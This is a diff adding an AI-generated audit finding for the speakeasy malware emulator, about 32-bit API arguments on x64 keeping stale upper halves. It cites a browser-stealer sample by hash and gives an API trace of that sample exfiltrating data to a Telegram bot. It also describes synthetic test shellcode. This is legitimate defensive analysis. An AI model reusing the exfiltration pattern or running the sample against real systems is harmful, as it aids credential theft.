@@ -1,0 +1,65 @@
+<details open>
+<summary><h2>Claude: VT audit finding</h2></summary>
+
+## Summary
+On x64, speakeasy gives every API handler the full 64-bit value of each argument register and stack slot, also for a 32-bit parameter (`DWORD`, `UINT`, `BOOL`, `int`). The Windows x64 ABI leaves the upper 32 bits of such an argument undefined, and compilers often write only the low half of a stack slot (`mov dword ptr [rsp+0x20], edx`). A handler then sees stale stack data in the upper half. Here `WinHttpSendRequest` gets `dwOptionalLength = 0x100000625` instead of 0x625, reads 4 GiB from the guest, and the run ends with an access violation at the call. The event shows the correct value (the renderer masks it), which hides the cause.
+
+## How we found it
+This came from the weekly VT audit of speakeasy `master` at commit `34b45ebc` (run: #SUMMARY). The sample came from the `evasion` stratum (sandbox tags `detect-debug-environment`, `long-sleeps`). The run ended with `invalid_read` of 0x28000 at 0x14000bc84 (`call qword ptr [rip + 0x1a626]`, the `WinHttpSendRequest` call) after 508 API events. The last API in the report, `FlsGetValue2`, is from the CRT exception filter after the fault. mandiant/speakeasy master `7006c559` stops at the same place.
+
+Sample:
+- `4da688c561ab126e8e9a9588f5e9547695731a66a18d04626cf61a47b1bd3f8b`: browser stealer with a Telegram bot exfiltration, MSVC, x64 exe. https://www.virustotal.com/gui/file/4da688c561ab126e8e9a9588f5e9547695731a66a18d04626cf61a47b1bd3f8b
+
+Reproduce:
+```
+git -C speakeasy checkout 34b45ebc
+python -m speakeasy -t 4da688c5...exe --limits-per-run-time 30 -o report.json
+# or: scripts/vt_audit/run_one.py <sample> <outdir>   (vt-audit branch)
+```
+
+## Details
+`speakeasy/binemu.py:449-468` (`get_func_argv`) reads full registers and full 8-byte stack slots; `speakeasy/windows/winemu.py:3449` passes that `argv` to the handler as is. Only the rendered event arguments are cut to the signature size. The handler, `speakeasy/winenv/api/usermode/winhttp.py:205-214` (upstream `7006c559`: lines 202-210):
+```python
+hRequest, lpszHeaders, dwHeadersLength, lpOptional, dwOptionalLength, dwTotalLength, dwContext = argv
+...
+if lpOptional and dwOptionalLength:
+    body = self.mem_read(lpOptional, dwOptionalLength)    # 0x100000625 bytes from 0x27000
+```
+Guest code:
+```
+0x14000bc6d: sub  edx, ecx                    ; body length 0x625
+0x14000bc74: mov  dword ptr [rsp+0x28], edx   ; dwTotalLength, low dword only
+0x14000bc78: mov  dword ptr [rsp+0x20], edx   ; dwOptionalLength, high dword of the slot = 1 (stale)
+0x14000bc84: call qword ptr [rip+0x1a626]     ; WinHttpSendRequest
+```
+API trace (fork):
+```
+winhttp.WinHttpConnect hSession=0xc0 | pswzServerName=api.telegram[.]org | nServerPort=INTERNET_DEFAULT_HTTPS_PORT -> 0xc4
+winhttp.WinHttpOpenRequest hConnect=0xc4 | pwszVerb=POST | pwszObjectName=/bot<token>/sendDocument | dwFlags=WINHTTP_FLAG_SECURE -> 0xc8
+winhttp.WinHttpAddRequestHeaders hRequest=0xc8 | lpszHeaders=Content-Type: multipart/form-data; ... -> 0x1
+winhttp.WinHttpSendRequest hRequest=0xc8 | lpOptional=0x27000 | dwOptionalLength=0x625 | dwTotalLength=0x625 -> None   ; read of 0x28000 fails
+```
+
+## Impact
+A monkeypatch cuts each integer argument (`INT`, `UINT`, `BOOL`, `DWORD` and other types of 4 bytes or less) to the size from its signature before the handler runs.
+
+| | API events | end |
+|---|---|---|
+| before | 508 | invalid_read 0x28000 at the WinHttpSendRequest call |
+| after | 553 | ExitProcess(0) |
+
+After the fix the POST to api.telegram[.]org runs, and the report has the `net_dns` and `net_http` events with the request body. The patch also changed 10 other arguments in this run that had stale upper halves: `dwFlags` of `WinHttpOpen` and `WinHttpOpenRequest`, `cchDest` of `LCMapStringEx`, and `cchWideChar` of `MultiByteToWideChar`. These did not change the result here, but any handler that uses such a value as a size, count or flag set can misbehave.
+
+Upstream fixed single handlers for this before (mandiant/speakeasy#383, `htons`/`ntohs` with high bits set; `MultiByteToWideChar` masks its own arguments), but no generic fix exists.
+
+## Suggested fix
+In `_handle_api_with_handler`, after `get_handler_signature`, mask every scalar argument to `ParamSig.size()` bytes. Keep the raw low bits and do not sign-extend. Do the same in the signature fallback. Pointer-sized types (`SIZE_T`, `ULONG_PTR`, handles, pointers) stay 64-bit. Handlers without a signature keep the full value.
+
+## Test case
+- Sample-based: run the sample with `--limits-per-run-time 30`; assert no `invalid_read` at 0x14000bc84 and a `net_http` POST event.
+- Synthetic: x64 shellcode writes 0xdeadbeef00000000 into `[rsp+0x20]`, then writes 4 into the low dword, and calls `VirtualAllocEx(-1, 0, 0x1000, MEM_COMMIT, flProtect)`, which reads its fifth argument (`flProtect` = 4, PAGE_READWRITE) from that slot. Assert that the call succeeds and the page is read-write.
+
+---
+_Generated by [Claude Code](https://claude.ai/code)_
+
+</details>
